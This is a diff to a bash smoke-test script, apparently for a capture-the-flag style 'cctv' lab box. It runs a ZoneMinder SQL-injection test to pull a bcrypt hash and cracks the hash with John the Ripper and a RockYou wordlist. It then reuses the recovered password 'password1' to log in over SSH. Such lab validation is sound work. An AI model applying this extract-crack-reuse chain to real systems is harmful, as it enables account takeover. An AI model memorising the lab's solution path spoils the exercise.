@@ -1,5 +1,6 @@
 #!/usr/bin/env bash
 set -euo pipefail
+umask 077
 
 CONTAINER="${CCTV_CONTAINER:-cctv}"
 BASE_URL="${CCTV_BASE_URL:-http://127.0.0.1:18080}"
@@ -121,16 +122,35 @@ MC_TEST_PATH="/tmp/cctv-motion-control-smoke.py"
 cleanup_cve_tests() {
   docker exec "$CONTAINER" rm -f "$ZM_TEST_PATH" "$ME_TEST_PATH" "$MC_TEST_PATH" >/dev/null 2>&1 || true
   docker exec "$CONTAINER" rm -rf /tmp/cctv-cve-2025-60787 /tmp/cctv-motion-control-2026 >/dev/null 2>&1 || true
+  rm -f /tmp/cctv-mark.hash /tmp/cctv-mark.pot /tmp/cctv-john.log
   if [ -n "$TUNNEL_PID" ]; then kill "$TUNNEL_PID" >/dev/null 2>&1 || true; wait "$TUNNEL_PID" 2>/dev/null || true; fi
 }
 trap cleanup_cve_tests EXIT
 
 docker cp "$TEST_DIR/zoneminder-sqli-smoke.py" "$CONTAINER:$ZM_TEST_PATH"
-docker exec "$CONTAINER" python3 "$ZM_TEST_PATH"
+sqli_output="$(docker exec "$CONTAINER" python3 "$ZM_TEST_PATH")"
+printf '%s\n' "$sqli_output"
+mark_hash="$(printf '%s\n' "$sqli_output" | sed -n 's/^MARK_BCRYPT_HASH=//p' | tail -n1)"
+test -n "$mark_hash"
+if [[ ! "$mark_hash" =~ ^\$2y\$10\$[./A-Za-z0-9]{53}$ ]]; then
+  echo "SQLi did not return a valid bcrypt cost-10 hash" >&2
+  exit 1
+fi
+
+wordlist="${CCTV_ROCKYOU_WORDLIST:-}"
+test -n "$wordlist" && test -s "$wordlist"
+printf 'mark:%s\n' "$mark_hash" > /tmp/cctv-mark.hash
+john --format=bcrypt --wordlist="$wordlist" --pot=/tmp/cctv-mark.pot /tmp/cctv-mark.hash >/tmp/cctv-john.log
+mark_password="$(john --show --format=bcrypt --pot=/tmp/cctv-mark.pot /tmp/cctv-mark.hash | awk -F: 'NR == 1 { print $2 }')"
+test "$mark_password" = "password1"
+printf '%s\n' "$mark_password" > /tmp/cctv-mark-password
+chmod 0600 /tmp/cctv-mark-password
+echo "RockYou-10 offline bcrypt cracking: PASS"
+
 
 # Authenticate as mark over SSH, inspect the maintenance log, and capture
 # the real loopback exchange from the player's account rather than docker exec.
-mark_password="opensesame"
+mark_password="$(cat /tmp/cctv-mark-password)"
 maintenance_log="$(sshpass -p "$mark_password" ssh "${SSH_ARGS[@]}" mark@127.0.0.1 'cat /opt/video/backups/server.log')"
 printf '%s\n' "$maintenance_log" | grep -q "Authorization as sa_mark successful"
 
